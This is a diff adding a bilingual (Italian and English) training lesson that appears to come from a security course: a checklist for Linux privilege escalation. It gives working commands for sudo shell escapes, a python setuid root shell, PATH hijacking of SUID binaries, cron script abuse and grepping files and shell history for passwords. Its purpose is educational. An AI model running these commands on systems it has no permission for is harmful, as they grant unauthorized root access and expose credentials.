@@ -1,0 +1,144 @@
+id: privesc-linux
+order: 30
+area: privesc
+level: facile
+minutes: 9
+title: {it: "Privilege escalation Linux: checklist", en: "Linux privilege escalation: checklist"}
+summary:
+  it: "Da utente normale a root: sudo, SUID, capability, cron, file scrivibili, credenziali. L'ordine in cui controllare."
+  en: "From normal user to root: sudo, SUID, capabilities, cron, writable files, credentials. The order to check them in."
+body:
+  it: |
+    Hai una shell da utente normale. Ora cerchi **qualcosa che gira con più privilegi e che puoi
+    influenzare**. Controlla in quest'ordine: dal più comune al più raro.
+
+    ## 1. sudo
+    ```
+    sudo -l
+    ```
+    Mostra cosa puoi eseguire come un altro utente. Esempi:
+    - `(root) NOPASSWD: /usr/bin/find` → `sudo find . -exec /bin/sh \; -quit`
+    - `(dev) NOPASSWD: /usr/bin/awk` → `sudo -u dev awk 'BEGIN {system("/bin/bash")}'`
+    - `(root) /usr/bin/vim` → in vim: `:!/bin/sh`
+
+    Il sito **GTFOBins** (gtfobins.github.io) elenca, per ogni programma, come usarlo per uscire dalla
+    restrizione. Regola: un programma che può eseguire comandi, scrivere file o aprire un editor, dato con
+    sudo, equivale a dare root.
+
+    ## 2. Capability
+    ```
+    getcap -r / 2>/dev/null
+    ```
+    Le capability danno a un programma *parte* dei poteri di root. `cap_setuid` su un interprete
+    (python, perl) è come root:
+    ```
+    /usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    ```
+
+    ## 3. File SUID
+    ```
+    find / -perm -4000 -type f 2>/dev/null
+    ```
+    Un file SUID gira con i permessi del **proprietario** (spesso root). I programmi di sistema
+    (`passwd`, `su`, `mount`) sono normali; cerca quelli **insoliti** (`/usr/local/bin/...`,
+    `/opt/...`) o presenti su GTFOBins. Un binario SUID che chiama un altro programma **senza
+    percorso assoluto** si può ingannare cambiando il `PATH`:
+    ```
+    strings /usr/local/bin/strumento | grep -i -E 'system|tar|cat|service'
+    echo '/bin/bash -p' > /tmp/tar; chmod +x /tmp/tar; PATH=/tmp:$PATH /usr/local/bin/strumento
+    ```
+
+    ## 4. Cron e servizi
+    ```
+    cat /etc/crontab; ls -la /etc/cron.d /etc/cron.*; ls -la /opt /srv
+    ```
+    Se root esegue uno script che **tu puoi modificare** (o in una cartella dove puoi scrivere), aggiungi
+    un comando e aspetta il prossimo giro. Controlla i permessi con `ls -la`.
+
+    ## 5. Credenziali sparse
+    ```
+    grep -rniE 'pass(word)?\s*[=:]' /etc /opt /var/www /home 2>/dev/null
+    ls -la ~ ; cat ~/.bash_history
+    find / -name "*.bak" -o -name "*.old" -o -name "*.conf" 2>/dev/null | head -50
+    ```
+    File di configurazione di applicazioni, backup, cronologia della shell: password riutilizzate per
+    altri utenti o per root (`su root`).
+
+    ## 6. Gruppi speciali
+    `id`: se sei in `docker`, `lxd`, `disk`, `adm` (legge i log) o `shadow`, hai già un percorso verso root
+    o verso dati sensibili.
+
+    ## 7. Kernel e software vecchi
+    `uname -a`, versioni dei programmi in esecuzione (`ps aux`). Gli exploit del kernel esistono ma sono
+    l'ultima risorsa: instabili e rumorosi.
+
+    ## Strumenti automatici
+    `linpeas.sh` fa tutto questo da solo e colora i risultati interessanti. Usalo dopo aver imparato a
+    farlo a mano: altrimenti non capisci cosa ti sta dicendo.
+  en: |
+    You have a normal user shell. Now you look for **something that runs with more privileges and that
+    you can influence**. Check in this order: from most to least common.
+
+    ## 1. sudo
+    ```
+    sudo -l
+    ```
+    Shows what you may run as another user. Examples:
+    - `(root) NOPASSWD: /usr/bin/find` → `sudo find . -exec /bin/sh \; -quit`
+    - `(dev) NOPASSWD: /usr/bin/awk` → `sudo -u dev awk 'BEGIN {system("/bin/bash")}'`
+    - `(root) /usr/bin/vim` → in vim: `:!/bin/sh`
+
+    **GTFOBins** (gtfobins.github.io) lists, for each program, how to use it to break out of the
+    restriction. Rule: a program that can run commands, write files or open an editor, granted through
+    sudo, is the same as giving root.
+
+    ## 2. Capabilities
+    ```
+    getcap -r / 2>/dev/null
+    ```
+    Capabilities give a program *part* of root's powers. `cap_setuid` on an interpreter (python, perl) is
+    the same as root:
+    ```
+    /usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    ```
+
+    ## 3. SUID files
+    ```
+    find / -perm -4000 -type f 2>/dev/null
+    ```
+    A SUID file runs with its **owner's** permissions (often root). System programs (`passwd`, `su`,
+    `mount`) are normal; look for **unusual** ones (`/usr/local/bin/...`, `/opt/...`) or ones listed on
+    GTFOBins. A SUID binary that calls another program **without an absolute path** can be fooled by
+    changing `PATH`:
+    ```
+    strings /usr/local/bin/tool | grep -i -E 'system|tar|cat|service'
+    echo '/bin/bash -p' > /tmp/tar; chmod +x /tmp/tar; PATH=/tmp:$PATH /usr/local/bin/tool
+    ```
+
+    ## 4. Cron and services
+    ```
+    cat /etc/crontab; ls -la /etc/cron.d /etc/cron.*; ls -la /opt /srv
+    ```
+    If root runs a script that **you can modify** (or that sits in a folder you can write to), append a
+    command and wait for the next run. Check permissions with `ls -la`.
+
+    ## 5. Scattered credentials
+    ```
+    grep -rniE 'pass(word)?\s*[=:]' /etc /opt /var/www /home 2>/dev/null
+    ls -la ~ ; cat ~/.bash_history
+    find / -name "*.bak" -o -name "*.old" -o -name "*.conf" 2>/dev/null | head -50
+    ```
+    Application config files, backups, shell history: passwords reused for other users or for root
+    (`su root`).
+
+    ## 6. Special groups
+    `id`: if you are in `docker`, `lxd`, `disk`, `adm` (reads logs) or `shadow`, you already have a path to
+    root or to sensitive data.
+
+    ## 7. Old kernels and software
+    `uname -a`, versions of running programs (`ps aux`). Kernel exploits exist but are the last resort:
+    unstable and noisy.
+
+    ## Automatic tools
+    `linpeas.sh` does all of this by itself and colours the interesting results. Use it after learning to
+    do it by hand, otherwise you will not understand what it is telling you.
